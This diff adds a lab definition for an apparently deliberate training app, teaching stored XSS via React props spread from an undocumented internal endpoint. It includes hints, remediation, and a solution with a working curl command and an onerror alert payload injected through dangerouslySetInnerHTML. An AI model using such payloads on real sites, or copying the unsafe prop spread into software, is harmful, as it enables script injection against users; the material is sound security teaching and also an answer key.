@@ -1,0 +1,108 @@
+id: rest-internal-profile-links
+order: 40
+title: React props from an undocumented REST endpoint
+category: rest-api
+technique: framework
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2/internal
+  docs: /api/v2/internal/openapi.json (not linked)
+difficulty: advanced
+summary: A React profile card spreads stored link objects into its elements; the endpoint that stores them is not in the public documentation.
+description: |
+  Profile pages have a **Links** card, drawn by a React component from the member's saved links. No page
+  lets you edit them, and the public OpenAPI document does not mention them. Find the endpoint the web client
+  was built against, and what the card does with each link object.
+
+  Make script run when **Priya Shah** opens your profile, `/people/alex.rivera`.
+application:
+  feature: Profile Links card (React)
+  route: /people/alex.rivera
+  method: PUT /api/v2/internal/profile-links (store) → GET /people/:handle (render, React island)
+vulnerable_input:
+  source: JSON body of an undocumented internal endpoint (array of objects)
+  name: links[] (any property)
+output_context: React element props (spread into <a>), including dangerouslySetInnerHTML
+sink: ProfileLink in src/client/cards.jsx — <a {...props}>
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-915
+      name: Improperly Controlled Modification of Dynamically-Determined Object Attributes
+learning_objectives:
+  - Find undocumented API documents and endpoints next to the public ones.
+  - Read a React component to see which props reach the DOM.
+  - Understand why spreading stored objects into JSX bypasses React's escaping.
+prerequisites:
+  - Completed "React dangerouslySetInnerHTML with Markdown messages".
+  - Completed "Unsafe URL handling around React's javascript: protection".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /people/alex.rivera.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/people/alex\.rivera$
+  victim_steps:
+    - login: victim
+    - goto: /people/alex.rivera
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-internal-profile-links). Links are restored from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-internal-profile-links", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/api/rest.js
+    - services/app/src/client/cards.jsx
+  region: lab:rest-internal-profile-links
+  vulnerable: The endpoint stores each link object whole; the React component spreads every property except label into the <a> element.
+  secure: The endpoint keeps only a text label and an http(s) href; the component passes exactly those two props.
+  secure_reference: services/app/src/api/rest.js and services/app/src/client/cards.jsx (#region lab:rest-internal-profile-links, secure branches)
+  data_flow:
+    - 'Discovery: your own profile loads GET /api/v2/internal/profile-links (named in /assets/cards.js); its answer carries Link: </api/v2/internal/openapi.json>; rel="service-desc"'
+    - 'Source: PUT /api/v2/internal/profile-links {"links": [{…any properties…}]}'
+    - 'Storage: profile_links.link_json'
+    - 'Transfer: GET /people/alex.rivera → <script type="application/json" id="profile-card-data">'
+    - 'Sink: const { label, ...props } = link; <a {...props}>{label}</a> — dangerouslySetInnerHTML is a prop'
+  root_cause: >-
+    The component treated stored objects as safe props. With a spread, the data decides which props exist,
+    including React's raw-HTML escape hatch; the endpoint stored whatever the client sent.
+  remediation: >-
+    Pass named props only (href and text), validate href as http(s), and have the API keep a fixed shape. Never
+    spread data from the server or the user into JSX.
+hints:
+  - Open your own profile with the Network tab open. The Links card makes a request the public API document does not list. Read its answer headers.
+  - The internal document says what the card does with each link object. Which React props render HTML?
+  - A link object can carry more than label and href.
+solution:
+  payload: '{"href":"https://alexrivera.example/type","dangerouslySetInnerHTML":{"__html":"<img src=x onerror=alert(document.domain)>"}}'
+  walkthrough: |
+    1. Open your own profile: the Links card calls `GET /api/v2/internal/profile-links` (the path is also in
+       `/assets/cards.js`). The answer has `Link: </api/v2/internal/openapi.json>; rel="service-desc"`.
+       That document describes `PUT /profile-links`: `ProfileLink` has `additionalProperties: true`, and "each
+       link object is handed to the profile card component as its properties".
+    2. Store a link with a raw-HTML prop (`label` is left out so the element has no children):
+       ```
+       curl -X PUT http://localhost:8280/api/v2/internal/profile-links \
+         -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"links":[{"label":"Portfolio","href":"https://alexrivera.example"},{"href":"https://alexrivera.example/type","dangerouslySetInnerHTML":{"__html":"<img src=x onerror=alert(document.domain)>"}}]}'
+       ```
+    3. Open your profile: the card renders the second link with the HTML inside it and the alert fires.
+    4. Run the victim simulation: Priya opens /people/alex.rivera.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /people/alex.rivera
+    - api:
+        method: PUT
+        path: /api/v2/internal/profile-links
+        json:
+          links:
+            - label: Portfolio
+              href: https://alexrivera.example
+            - href: https://alexrivera.example/type
+              dangerouslySetInnerHTML:
+                __html: '<img src=x onerror=alert(document.domain)>'
